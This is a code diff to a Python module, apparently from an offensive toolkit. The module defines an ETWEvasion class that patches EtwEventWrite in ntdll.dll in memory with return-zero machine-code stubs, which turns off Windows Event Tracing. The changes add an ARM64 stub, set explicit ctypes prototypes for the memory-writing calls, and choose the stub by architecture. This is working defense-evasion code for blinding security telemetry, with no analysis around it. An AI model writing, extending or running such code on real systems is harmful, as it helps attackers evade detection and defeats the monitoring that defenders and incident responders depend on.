@@ -20,8 +20,10 @@ Usage::
     # ... do work ...
     evasion.restore()   # ETW restored
 """
+
 from __future__ import annotations
 
+import contextlib
 import ctypes
 import logging
 import platform
@@ -41,13 +43,52 @@ PAGE_EXECUTE_READ = 0x20
 # ── x86-64 stub: ``xor eax, eax ; ret`` ─────────────────────────────
 #   31 C0    xor eax, eax   (set return value to 0 = STATUS_SUCCESS)
 #   C3       ret            (return immediately)
-_RET0_STUB_X64 = b"\x31\xC0\xC3"
+_RET0_STUB_X64 = b"\x31\xc0\xc3"
 
 # ── x86 (WoW64) stub: ``xor eax, eax ; ret 0x14`` ──────────────────
 #   EtwEventWrite on 32-bit uses stdcall with 5 args (0x14 bytes).
 #   31 C0       xor eax, eax
 #   C2 14 00    ret 0x14
-_RET0_STUB_X86 = b"\x31\xC0\xC2\x14\x00"
+_RET0_STUB_X86 = b"\x31\xc0\xc2\x14\x00"
+
+# ── ARM64 stub: ``mov w0, #0 ; ret`` ───────────────────────────────
+#   00 00 80 52    mov w0, #0   (return STATUS_SUCCESS in x0/w0)
+#   C0 03 5F D6    ret
+_RET0_STUB_ARM64 = b"\x00\x00\x80\x52\xc0\x03\x5f\xd6"
+
+
+def _configure_kernel32() -> Any:
+    """Set explicit ctypes prototypes so 64-bit pointers are not truncated."""
+    kernel32 = ctypes.windll.kernel32  # type: ignore[attr-defined]
+    kernel32.GetModuleHandleW.argtypes = [ctypes.c_wchar_p]
+    kernel32.GetModuleHandleW.restype = ctypes.c_void_p
+    kernel32.GetProcAddress.argtypes = [ctypes.c_void_p, ctypes.c_char_p]
+    kernel32.GetProcAddress.restype = ctypes.c_void_p
+    kernel32.VirtualProtect.argtypes = [
+        ctypes.c_void_p,
+        ctypes.c_size_t,
+        ctypes.c_ulong,
+        ctypes.POINTER(ctypes.c_ulong),
+    ]
+    kernel32.VirtualProtect.restype = ctypes.c_int
+    kernel32.ReadProcessMemory.argtypes = [
+        ctypes.c_void_p,
+        ctypes.c_void_p,
+        ctypes.c_void_p,
+        ctypes.c_size_t,
+        ctypes.POINTER(ctypes.c_size_t),
+    ]
+    kernel32.ReadProcessMemory.restype = ctypes.c_int
+    kernel32.WriteProcessMemory.argtypes = [
+        ctypes.c_void_p,
+        ctypes.c_void_p,
+        ctypes.c_void_p,
+        ctypes.c_size_t,
+        ctypes.POINTER(ctypes.c_size_t),
+    ]
+    kernel32.WriteProcessMemory.restype = ctypes.c_int
+    kernel32.GetLastError.restype = ctypes.c_ulong
+    return kernel32
 
 
 class ETWEvasion:
@@ -131,7 +172,7 @@ class ETWEvasion:
 
     def _apply_patch(self) -> bool:
         """Core patching logic (Windows only)."""
-        kernel32 = ctypes.windll.kernel32  # type: ignore[attr-defined]
+        kernel32 = _configure_kernel32()
 
         # ── Step 1: Locate EtwEventWrite in ntdll.dll ────────────
         ntdll_handle = kernel32.GetModuleHandleW("ntdll.dll")
@@ -144,12 +185,18 @@ class ETWEvasion:
             logger.error("Failed to locate EtwEventWrite in ntdll.dll")
             return False
 
-        self._func_address = func_addr
+        self._func_address = int(func_addr)
 
         # Choose stub based on architecture
         import struct as _struct
-        is_64bit = _struct.calcsize("P") == 8
-        self._stub = _RET0_STUB_X64 if is_64bit else _RET0_STUB_X86
+
+        machine = platform.machine().lower()
+        if machine in {"arm64", "aarch64"}:
+            self._stub = _RET0_STUB_ARM64
+        elif _struct.calcsize("P") == 8:
+            self._stub = _RET0_STUB_X64
+        else:
+            self._stub = _RET0_STUB_X86
         patch_size = len(self._stub)
 
         # ── Step 2: Read original bytes ──────────────────────────
@@ -173,7 +220,8 @@ class ETWEvasion:
 
         logger.debug(
             "EtwEventWrite at 0x%x, original bytes: %s",
-            func_addr, self._original_bytes.hex(),
+            func_addr,
+            self._original_bytes.hex(),
         )
 
         # ── Step 3: Make page writable ───────────────────────────
@@ -216,7 +264,8 @@ class ETWEvasion:
         self._patched = True
         logger.info(
             "ETW evasion active — EtwEventWrite patched at 0x%x (%d bytes)",
-            func_addr, patch_size,
+            func_addr,
+            patch_size,
         )
         return True
 
@@ -226,7 +275,7 @@ class ETWEvasion:
             logger.warning("No original bytes saved; cannot restore ETW")
             return False
 
-        kernel32 = ctypes.windll.kernel32  # type: ignore[attr-defined]
+        kernel32 = _configure_kernel32()
         patch_size = len(self._original_bytes)
 
         # Make writable
@@ -281,7 +330,5 @@ class ETWEvasion:
     def __del__(self) -> None:
         """Attempt to restore on garbage collection."""
         if self._patched:
-            try:
+            with contextlib.suppress(Exception):
                 self.restore()
-            except Exception:
-                pass
